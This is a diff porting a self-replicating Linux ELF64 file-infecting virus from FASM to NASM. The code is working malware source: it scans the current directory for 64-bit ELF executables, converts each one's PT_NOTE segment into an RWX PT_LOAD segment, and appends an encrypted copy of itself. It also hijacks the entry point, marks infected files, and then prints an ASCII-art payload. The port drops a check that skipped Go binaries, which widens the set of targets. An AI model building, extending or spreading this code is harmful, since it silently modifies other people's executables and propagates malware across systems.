@@ -1,92 +1,124 @@
+; NASM port of the original FASM virus.
+; build: nasm -f bin virus.asm -o bin/virus
 
-format ELF64 executable 3
+bits 64
+org 0x400000                    ; same base address FASM uses for "format ELF64 executable"
+
+;;; ELF64 header and program header
+;; FASM generated these automatically; NASM needs them written out.
+elf_header:
+    db 0x7f, 'E', 'L', 'F'      ; e_ident magic
+    db 2                        ; EI_CLASS: ELFCLASS64 (EI_CLASS = 4)
+    db 1                        ; EI_DATA: little endian
+    db 1                        ; EI_VERSION: EV_CURRENT
+    db 0                        ; EI_OSABI: System V
+    times 8 db 0                ; EI_ABIVERSION and padding (EI_PAD = 9 marks infection)
+    dw 2                        ; e_type: ET_EXEC
+    dw 0x3e                     ; e_machine: EM_X86_64
+    dd 1                        ; e_version
+    dq virus_start              ; e_entry
+    dq 64                       ; e_phoff: program header directly follows this header
+    dq 0                        ; e_shoff: no section headers
+    dd 0                        ; e_flags
+    dw 64                       ; e_ehsize
+    dw 56                       ; e_phentsize
+    dw 1                        ; e_phnum
+    dw 0                        ; e_shentsize
+    dw 0                        ; e_shnum
+    dw 0                        ; e_shstrndx
+
+program_header:                 ; one PT_LOAD covering the whole file
+    dd 1                        ; p_type: PT_LOAD
+    dd 7                        ; p_flags: PF_R | PF_W | PF_X
+    dq 0                        ; p_offset
+    dq 0x400000                 ; p_vaddr
+    dq 0x400000                 ; p_paddr
+    dq file_end - 0x400000      ; p_filesz
+    dq file_end - 0x400000      ; p_memsz
+    dq 0x1000                   ; p_align
 
 ;;; system calls
-SYS_WRITE = 1
-SYS_OPEN = 2
-SYS_CLOSE = 3
-SYS_STAT = 4
-SYS_FSTAT = 5
-SYS_LSEEK = 8
-SYS_MMAP = 9
-SYS_MPROTECT = 10
-SYS_MUNMAP = 11
-SYS_MSYNC = 26
-SYS_EXIT = 60
-SYS_UNLINK = 87
-SYS_GETDENTS64 = 217
+SYS_WRITE equ 1
+SYS_OPEN equ 2
+SYS_CLOSE equ 3
+SYS_STAT equ 4
+SYS_FSTAT equ 5
+SYS_LSEEK equ 8
+SYS_MMAP equ 9
+SYS_MPROTECT equ 10
+SYS_MUNMAP equ 11
+SYS_MSYNC equ 26
+SYS_EXIT equ 60
+SYS_UNLINK equ 87
+SYS_GETDENTS64 equ 217
 
 ;;; offsets in useful structs
 ;; from struct linux_dirent64 in /usr/include/dirent.h
-D_RECLEN = 8 + 8                ; sizeof ino64_t + sizeof off64_t
-D_TYPE = 8 + 8 + 2              ; sizeof ino64_t + sizeof off64_t + sizeof unsigned short
-D_NAME = 8 + 8 + 3              ; sizeof ino64_t + sizeof off64_t + sizeof unsigned short + sizeof char
+D_RECLEN equ 8 + 8                ; sizeof ino64_t + sizeof off64_t
+D_TYPE equ 8 + 8 + 2              ; sizeof ino64_t + sizeof off64_t + sizeof unsigned short
+D_NAME equ 8 + 8 + 3              ; sizeof ino64_t + sizeof off64_t + sizeof unsigned short + sizeof char
 
 ;; from struct Elf64_Ehdr
-E_ENTRY = 16+2+2+4
-E_PHOFF = 16+2+2+4+8
-E_PHENTSIZE = 16+2+2+4+8+8+8+4+2
-E_PHNUM = 16+2+2+4+8+8+8+4+2+2
+E_ENTRY equ 16+2+2+4
+E_PHOFF equ 16+2+2+4+8
+E_PHENTSIZE equ 16+2+2+4+8+8+8+4+2
+E_PHNUM equ 16+2+2+4+8+8+8+4+2+2
 
 ;; from struct Elf64_Phdr
-P_TYPE = 0                      ; type: PT_NOTE, PT_LOAD, PT_DYNAMIC, etc
-P_FLAGS = 4
-P_OFFSET = 4+4
-P_VADDR = 4+4+8
-P_PADDR = 4+4+8+8
-P_FILESZ = 4+4+8+8+8
-P_MEMSZ = 4+4+8+8+8+8
-P_ALIGN = 4+4+8+8+8+8+8
+P_TYPE equ 0                      ; type: PT_NOTE, PT_LOAD, PT_DYNAMIC, etc
+P_FLAGS equ 4
+P_OFFSET equ 4+4
+P_VADDR equ 4+4+8
+P_PADDR equ 4+4+8+8
+P_FILESZ equ 4+4+8+8+8
+P_MEMSZ equ 4+4+8+8+8+8
+P_ALIGN equ 4+4+8+8+8+8+8
 
 
 ;; from /usr/include/elf.h, e_ident member of Elf64_Ehdr struct
-EI_CLASS = 4                    ; past 4 magic bytes 0x7f, 'E', 'L', 'F'
-EI_PAD = 9                      ; offset of unused bytes in e_ident
+EI_CLASS equ 4                    ; past 4 magic bytes 0x7f, 'E', 'L', 'F'
+EI_PAD equ 9                      ; offset of unused bytes in e_ident
 ;; from struct stat
-ST_SIZE = 48
+ST_SIZE equ 48
 
 ;;; options
-O_RDWR = 2
-O_RDONLY = 0
-DT_REG = 8                      ; from /usr/include/dirent.h
-PROT_READ = 4
-PROT_WRITE = 2
-MAP_SHARED = 1
-NULL = 0                        ; for clarity with mmap()
-MS_SYNC = 4                     ; for msync, immediately syncs the mmaped file to disk
-SEEK_END = 2
-PT_NOTE = 4
-PT_LOAD = 1
-PF_R = 4                        ; both used to set infected segment to RX
-PF_W = 2
-PF_X = 1                        ; both used to set infected segment to RX
+O_RDWR equ 2
+O_RDONLY equ 0
+DT_REG equ 8                      ; from /usr/include/dirent.h
+PROT_READ equ 4
+PROT_WRITE equ 2
+MAP_SHARED equ 1
+NULL equ 0                        ; for clarity with mmap()
+MS_SYNC equ 4                     ; for msync, immediately syncs the mmaped file to disk
+SEEK_END equ 2
+PT_NOTE equ 4
+PT_LOAD equ 1
+PF_R equ 4                        ; both used to set infected segment to RX
+PF_W equ 2
+PF_X equ 1                        ; both used to set infected segment to RX
 
-ELFCLASS64 = 2
+ELFCLASS64 equ 2
 
 ;;; virus offsets
-DELTA_ADDRESS = 0               ; stack offset for storing delta offset (offset of virus in memory)
-THIS_FILE = 8                   ; stack offset for storing stat struct for this file, argv[0]
-OTHER_FILE = 200                ; stack offset for storing stat structs for other files
-NOTE_NAME  = 800                ; stack offset for storing PT_NOTE name, to ignore Go binaries
-DIRENTS = 1000                  ; stack offset for storing directory entries
-OEP = 4000                      ; original entry point of file, to jmp to at the end
-RJMP = 4050                     ; holds jmp from end of virus to start of file
+DELTA_ADDRESS equ 0               ; stack offset for storing delta offset (offset of virus in memory)
+THIS_FILE equ 8                   ; stack offset for storing stat struct for this file, argv[0]
+OTHER_FILE equ 200                ; stack offset for storing stat structs for other files
+NOTE_NAME  equ 800                ; stack offset for storing PT_NOTE name
+DIRENTS equ 1000                  ; stack offset for storing directory entries
+OEP equ 4000                      ; original entry point of file, to jmp to at the end
+RJMP equ 4050                     ; holds jmp from end of virus to start of file
 
 ;;; virus constants
-VIRUS_STACK = 5000              ; number of stack bytes for virus activities
-GETDENTS_COUNT = 2048           ; number of bytes for storing directory entries
-VIRUS_IDENTIFIER = 0x00434f52   ; 'ROC', used to mark infected executables
-GOBIN_IDENTIFIER = 0x00006f47   ; Go\x00\x00, PT_NOTE name field for Go binaries
-VIRUS_SIZE = 931                ; size of virus code, used to check if this is gen 0
+VIRUS_STACK equ 5000              ; number of stack bytes for virus activities
+GETDENTS_COUNT equ 2048           ; number of bytes for storing directory entries
+VIRUS_IDENTIFIER equ 0x00434f52   ; 'ROC', used to mark infected executables
+GOBIN_IDENTIFIER equ 0x00006f47   ; Go\x00\x00, PT_NOTE name field for Go build ID note
+VIRUS_SIZE equ 931                ; size of virus code, used to check if this is gen 0
 
 
-segment readable writable executable
-
-entry virus_start
-
-virus_start:
 ;;; BEGIN DECRYPT STUB
 
+virus_start:
     jmp pre_stub+4
 pre_stub:
     dd 0xcafebeef               ; junk code, will be jumped over
@@ -200,10 +232,10 @@ get_files:
     xor r12, r12                ; holds fd of current file
     xor rcx, rcx                ; zero dirent offset before file_loop
 
-;;; loop through entries    
+;;; loop through entries
 file_loop:
     push rcx
-    
+
     ;; this is a file, so let's open it
     lea rdi, [r15 + DIRENTS + rcx + D_NAME] ; filename: current file
     xor rdx, rdx                         ; flags: 0
@@ -228,9 +260,9 @@ file_loop:
 
     ;; mmap opened file
     mov r10, MAP_SHARED                   ; flags: MAP_SHARED
-    xor r9, r9                            ; offset 0 in fd 
+    xor r9, r9                            ; offset 0 in fd
     mov r8, r12                           ; fd
-    mov rdx, PROT_READ or PROT_WRITE      ; 0x4 | 0x2 = 0x6 (RW)
+    mov rdx, PROT_READ | PROT_WRITE       ; 0x4 | 0x2 = 0x6 (RW)
     mov rsi, [r15 + OTHER_FILE + ST_SIZE] ; size of current file
     mov rdi, NULL
     mov rax, SYS_MMAP
@@ -243,7 +275,7 @@ file_loop:
     ;; save memory address
     mov r11, rax
     ;; perform checks on file
-    
+
     ;; check if ELF
     cmp dword [r11], 0x464c457f         ; 0x7f, 'E', 'L', 'F'
     jnz .unmap_file
@@ -251,28 +283,28 @@ file_loop:
     ;; check if 64 bit
     cmp byte [r11 + EI_CLASS], ELFCLASS64
     jnz .unmap_file
-    
+
     ;; unmap if identifier is present
     cmp dword [r11 + EI_PAD], VIRUS_IDENTIFIER
     jz .unmap_file
 
     ;; infect file
-    
+
 
     ;; search through phdr entries
     xor rcx, rcx                                    ; initialize counter to zero
     xor rax, rax                                    ; address of phdrs
     xor r13, r13                                    ; offset of phdr, phentsize++
-    
-    mov word cx, [r11+E_PHNUM]                      ; loop counter: # of phdrs
+
+    mov cx, [r11+E_PHNUM]                           ; loop counter: # of phdrs
     mov rdx, [r11+E_PHOFF]                          ; rdx: offset from start of phdrs
     lea rax, [r11 + rdx]                            ; rax: address of phdrs (start + e_phoff)
-    
+
 
 .search_phdrs:
     cmp dword [rax + r13 + P_TYPE], PT_NOTE
     jz .patch_phdr
-    add r13w, word [r11+E_PHENTSIZE]                      ; increment offset by phentsize
+    add r13w, [r11+E_PHENTSIZE]                           ; increment offset by phentsize
     loop .search_phdrs
 
     ;; exited loop without finding PT_NOTE, so just go to next file
@@ -280,18 +312,9 @@ file_loop:
 
 .patch_phdr:
 
-    ;; final check: unmap if this is a Go binary
-
-    mov rdx, qword [rax + r13 + P_OFFSET]                 ; get addr
-    add rdx, 12                                           ; 12 is offset of PT_NOTE name
-    
-    cmp dword [r11 + rdx], GOBIN_IDENTIFIER               ;
-    jz .unmap_file
-
-
     mov dword [rax + r13 + P_TYPE], PT_LOAD               ; set type to PT_LOAD
-    ;; mov dword [rax + r13 + P_FLAGS], PF_R or PF_X         ; set RX permissions
-    mov dword [rax + r13 + P_FLAGS], PF_R or PF_W or PF_X ; set RWX permissions BUG: fix this maybe?
+    ;; mov dword [rax + r13 + P_FLAGS], PF_R | PF_X         ; set RX permissions
+    mov dword [rax + r13 + P_FLAGS], PF_R | PF_W | PF_X   ; set RWX permissions BUG: fix this maybe?
     mov dword [rax + r13 + P_ALIGN], 0x200000             ; alignment of LOAD segment
 
     push r12                    ; use r12 but save as it holds the fd
@@ -305,7 +328,7 @@ file_loop:
 
     add qword [rax + r13 + P_MEMSZ], virus_end - virus_start + 5    ; virus + oep jmp
     add qword [rax + r13 + P_FILESZ], virus_end - virus_start + 5
-    
+
 .patch_ehdr:
     mov dword [r11 + EI_PAD], VIRUS_IDENTIFIER      ; mark file as infected
     push r12
@@ -356,7 +379,7 @@ file_loop:
     mov bl, byte [rsp + key - virus_start]
 
     ;; add jump to virus code on stack
-    mov r8d, dword [r15 + RJMP + 1]
+    mov r8d, [r15 + RJMP + 1]
     mov byte [rsp + virus_end - virus_start], 0xe9 ; add e9 jmp opcode
     mov dword [rsp + virus_end - virus_start + 1], r8d ; add relative jmp offset
 
@@ -414,7 +437,7 @@ file_loop:
     xor rdx, rdx
     xor rdi, rdi
     xor rsi, rsi
-    
+
     mov rdx, MS_SYNC
     mov rsi, [r15 + OTHER_FILE + ST_SIZE]
     mov rdi, r11
@@ -437,21 +460,21 @@ file_loop:
 ;;; check if we are done and put offset of next entry in rcx
 .next_entry:
     pop rcx
-    add cx, word [r15 + DIRENTS + rcx + D_RECLEN] ; move to next dirent structure
+    add cx, [r15 + DIRENTS + rcx + D_RECLEN] ; move to next dirent structure
     cmp rcx, [r15 + 990]                       ; if rcx == getdents64() return value, we are done
     jne file_loop
 
 
 ;;; we're out of the file loop, run the payload
-    
+
     call payload
 msg:
-    include 'art.asm'           ; include payload at this line
-    len = $-msg
+    %include "art.asm"          ; include payload at this line
+    len equ $-msg
 
 payload:                        ; a noticeable but not invasive payload
     pop rsi                     ; address of string on stack after call
-    mov rdx, len                ; length of string defined by fasm
+    mov rdx, len                ; length of string defined by nasm
     mov rdi, 1                  ; we are writing to stdout
     mov rax, SYS_WRITE
     syscall
@@ -468,3 +491,5 @@ virus_end:                      ; on gen 0 call exit
     xor rdi, rdi
     ;mov rdi, 42                 ; code in this file under virus_end
     syscall                     ; will only run on generation 0
+
+file_end:
